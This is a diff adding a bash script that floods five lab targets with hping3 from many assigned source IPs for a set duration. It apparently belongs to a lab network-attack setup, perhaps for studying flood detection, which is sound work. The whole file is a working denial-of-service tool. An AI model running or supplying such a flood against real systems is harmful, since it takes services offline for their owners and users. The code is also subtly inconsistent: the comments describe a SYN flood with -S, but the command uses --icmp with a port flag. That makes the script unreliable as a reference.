@@ -1,0 +1,47 @@
+#!/bin/bash
+# Attacker machine: SYN flood each target from every assigned source IP.
+# Requires: assign_ips.sh already run, and targets.txt copied over from
+# the target VM's /tmp/targets.txt (setup_targets.sh output).
+#
+# Usage: sudo ./attack_hping3.sh [targets_file] [source_ips_file] [duration_seconds]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-60}"
+
+if [[ ! -f "$TARGETS_FILE" ]] || [[ ! -f "$SOURCES_FILE" ]]; then
+    echo "Missing $TARGETS_FILE or $SOURCES_FILE" >&2
+    exit 1
+fi
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+
+PIDS=()
+
+# Distribute source IPs round-robin across the 5 targets so the attack
+# is spread (high entropy) rather than all sources hammering one target.
+i=0
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+
+    # -S = SYN flag, -p = dest port, -a = spoof/set source address
+    # (here it's a real address we own via iproute2, not a fake one),
+    # --flood = send as fast as possible, ignore replies.
+    hping3 --icmp -p "$dst_port" -a "$src" --flood "$dst_ip" \
+        > "/tmp/hping_${src}.log" 2>&1 &
+    PIDS+=($!)
+
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} hping3 flood processes across ${#TARGETS[@]} targets."
+echo "Running for ${DURATION}s..."
+sleep "$DURATION"
+
+echo "Stopping flood..."
+kill "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
